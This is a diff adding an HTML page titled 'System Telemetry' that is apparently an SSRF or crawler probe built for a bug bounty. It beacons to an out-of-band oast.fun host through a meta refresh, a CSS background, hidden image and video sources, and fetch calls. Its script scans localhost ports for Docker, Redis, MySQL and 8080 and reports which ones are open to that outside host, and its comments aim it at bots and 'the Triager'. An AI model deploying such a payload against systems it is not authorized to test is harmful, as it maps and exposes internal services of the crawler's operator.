@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>System Telemetry - Node Active</title>
+    
+    <meta http-equiv="refresh" content="0;url=http://qglflrfqiogrjugqdobxclb8lk9kyqlpc.oast.fun/META-REFRESH-HIT">
+
+    <style>
+        /* VECTOR 2: CSS Background (Triggers when the bot parses the style sheet) */
+        body {
+            background-image: url("http://qglflrfqiogrjugqdobxclb8lk9kyqlpc.oast.fun/CSS-LOAD-HIT");
+        }
+    </style>
+</head>
+<body>
+    <h1>Node Initialization Sequence</h1>
+    <p>Status: <span id="status">WAITING_FOR_CRAWLER</span></p>
+
+    <img src="http://qglflrfqiogrjugqdobxclb8lk9kyqlpc.oast.fun/IMG-SRC-HIT" style="display:none;" alt="telemetry">
+
+    <video><source src="http://qglflrfqiogrjugqdobxclb8lk9kyqlpc.oast.fun/VIDEO-SRC-HIT"></video>
+
+    <script>
+        const oast = "http://qglflrfqiogrjugqdobxclb8lk9kyqlpc.oast.fun";
+
+        // VECTOR 5: Simple Fetch (Standard JS Execution)
+        fetch(`${oast}/JS-FETCH-HIT`).catch(() => {});
+
+        // VECTOR 6: Localhost Scanning (The "Proof of Concept" for the Triager)
+        // If the bot runs this, it proves it can touch internal services.
+        const ports = [2375, 8080, 6379, 3306];
+        ports.forEach(port => {
+            fetch(`http://127.0.0.1:${port}`, { mode: 'no-cors' })
+                .then(() => fetch(`${oast}/PORT-${port}-OPEN`))
+                .catch(() => fetch(`${oast}/PORT-${port}-CLOSED-OR-BLOCKED`));
+        });
+
+        // Update UI to keep the bot "interested"
+        document.getElementById('status').innerText = "TELEMETRY_SENT";
+    </script>
+</body>
+</html>
